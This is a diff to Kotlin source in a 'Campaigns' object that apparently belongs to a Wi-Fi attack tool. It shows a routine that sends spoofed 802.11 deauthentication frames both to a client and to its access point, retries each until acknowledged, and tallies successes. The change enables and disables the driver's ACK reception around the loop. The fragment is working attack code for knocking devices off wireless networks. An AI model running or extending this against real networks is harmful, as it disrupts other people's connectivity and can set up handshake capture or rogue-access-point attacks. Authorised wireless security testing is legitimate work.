@@ -256,15 +256,21 @@ object Campaigns {
         val clientDeauth = buildDeauth(client, bssid, bssid, 7, duration = deauthNavBytes(clientMac))
         val apDeauth = buildDeauth(bssid, client, bssid, 7, duration = deauthNavBytes(ap.bssid))
         val res = DeauthStats(measured = true)
-        for (i in 0 until rounds) {
-            if (host.stopFlag.get()) break
-            val landedClient = sendUntilAck(host, clientDeauth, bssid, 60)
-            res.clientSent++
-            if (landedClient) res.clientAcks++
-            val landedAp = sendUntilAck(host, apDeauth, client, 60)
-            res.apSent++
-            if (landedAp) res.apAcks++
-            delay(10)
+        val driver = host.driverOrNull
+        try {
+            try { driver?.enableRxAcks(true) } catch (_: Exception) { }
+            for (i in 0 until rounds) {
+                if (host.stopFlag.get()) break
+                val landedClient = sendUntilAck(host, clientDeauth, bssid, 60)
+                res.clientSent++
+                if (landedClient) res.clientAcks++
+                val landedAp = sendUntilAck(host, apDeauth, client, 60)
+                res.apSent++
+                if (landedAp) res.apAcks++
+                delay(10)
+            }
+        } finally {
+            try { driver?.enableRxAcks(false) } catch (_: Exception) { }
         }
         return res
     }
